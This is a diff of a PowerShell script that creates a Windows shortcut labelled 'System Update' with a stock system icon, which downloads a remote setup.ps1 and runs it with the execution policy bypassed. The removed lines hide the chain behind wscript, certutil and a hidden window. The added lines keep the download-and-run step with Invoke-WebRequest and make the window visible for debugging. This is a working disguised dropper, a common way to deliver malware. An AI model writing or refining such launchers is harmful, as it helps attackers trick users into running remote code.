@@ -1,30 +1,40 @@
 # ==========================================
 # CONFIGURATION
 # ==========================================
-$Ps1Url = "http://dagger-domain.com/setup.ps1" 
+$Ps1Url = "https://github.com/thomas39521/dagger/raw/main/setup.ps1" 
 $LocalPs1Name = "setup.ps1"
-
-$DestinationPath = Join-Path $env:TEMP $LocalPs1Name
-
-# ==========================================
-# Build the hidden execution string
-# ==========================================
-$VbsCommand = "CreateObject(""WScript.Shell"").Run ""cmd /c certutil.exe -urlcache -f $Ps1Url $DestinationPath && powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File $DestinationPath"", 0, False"
+$DestinationPath = "C:\ProgramData\$LocalPs1Name"
 
 # ==========================================
-# Create the .lnk file
+# Key fix: Build plain text command, no longer use Base64 hiding
 # ==========================================
-$ShortcutPath = Join-Path $PSScriptRoot "DaggerLauncher.lnk"
+# 1. Download the PS1 file first (use a simple command, don't put it in the shortcut)
+# We write a small preparatory script to download the payload
+$PrepScript = @"
+`$ProgressPreference = 'SilentlyContinue'
+Invoke-WebRequest -Uri '$Ps1Url' -OutFile '$DestinationPath' -UseBasicParsing
+Start-Process powershell.exe -ArgumentList '-NoProfile -ExecutionPolicy Bypass -File `"$DestinationPath`"' -WindowStyle Normal
+"@
+
+# Save this preparatory script locally (temporary file)
+$PrepFile = "C:\ProgramData\run_setup.ps1"
+Set-Content -Path $PrepFile -Value $PrepScript -Encoding UTF8
+
+# ==========================================
+# Create the .lnk file (point to the local preparatory script)
+# ==========================================
+$ShortcutPath = "D:\JongUiSong Data\dagger\DaggerLauncher.lnk" 
 $WshShell = New-Object -ComObject WScript.Shell
 $Shortcut = $WshShell.CreateShortcut($ShortcutPath)
 
-$Shortcut.TargetPath = "wscript.exe"
-$Shortcut.Arguments = "-e:vbscript `"$VbsCommand`""
-$Shortcut.WorkingDirectory = $PSScriptRoot
-$Shortcut.IconLocation = "C:\Windows\System32\shell32.dll,13"
+$Shortcut.TargetPath = "powershell.exe"
+# Execute the local preparatory script directly, not the encoded command
+$Shortcut.Arguments = "-NoProfile -ExecutionPolicy Bypass -File `"$PrepFile`""
+$Shortcut.WorkingDirectory = "D:\JongUiSong Data\dagger"
+$Shortcut.IconLocation = "C:\Windows\System32\shell32.dll,13" 
 $Shortcut.Description = "System Update"
-$Shortcut.WindowStyle = 7
+$Shortcut.WindowStyle = 1 # Change to normal window style (1), so you can see the error
 
 $Shortcut.Save()
 
-Write-Host "Hidden shortcut created successfully at: $ShortcutPath" -ForegroundColor Green
+Write-Host "Shortcut generated at: $ShortcutPath" -ForegroundColor Green
